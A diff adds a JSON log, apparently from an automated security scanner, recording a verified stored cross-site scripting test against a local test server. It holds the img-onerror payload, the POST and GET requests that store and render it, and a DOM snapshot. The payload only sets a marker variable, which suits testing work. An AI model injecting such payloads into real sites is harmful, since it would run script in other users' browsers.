@@ -1,0 +1,64 @@
+{
+  "runId": "1795787118874-stored",
+  "vector": "stored",
+  "target": "http://127.0.0.1:59606/stored",
+  "startedAt": "2026-11-27T13:45:18.874Z",
+  "payload": "<img src=x onerror=\"window.__prooflockExecuted='stored'\">",
+  "consoleEvents": [
+    {
+      "type": "error",
+      "text": "Failed to load resource: the server responded with a status of 404 (Not Found)"
+    }
+  ],
+  "networkEvents": [
+    {
+      "event": "request",
+      "method": "GET",
+      "url": "http://127.0.0.1:59606/",
+      "postData": null
+    },
+    {
+      "event": "response",
+      "status": 200,
+      "url": "http://127.0.0.1:59606/"
+    },
+    {
+      "event": "request",
+      "method": "POST",
+      "url": "http://127.0.0.1:59606/stored",
+      "postData": "{\"message\":\"<img src=x onerror=\\\"window.__prooflockExecuted='stored'\\\">\"}"
+    },
+    {
+      "event": "response",
+      "status": 201,
+      "url": "http://127.0.0.1:59606/stored"
+    },
+    {
+      "event": "request",
+      "method": "GET",
+      "url": "http://127.0.0.1:59606/stored",
+      "postData": null
+    },
+    {
+      "event": "response",
+      "status": 200,
+      "url": "http://127.0.0.1:59606/stored"
+    },
+    {
+      "event": "request",
+      "method": "GET",
+      "url": "http://127.0.0.1:59606/x",
+      "postData": null
+    },
+    {
+      "event": "response",
+      "status": 404,
+      "url": "http://127.0.0.1:59606/x"
+    }
+  ],
+  "domSnapshot": "<img src=\"x\" onerror=\"window.__prooflockExecuted='stored'\">",
+  "exploitExecuted": true,
+  "status": "VERIFIED_XSS",
+  "screenshot": "xss_replay_1795787118874-stored.png",
+  "completedAt": "2026-11-27T13:45:19.011Z"
+}
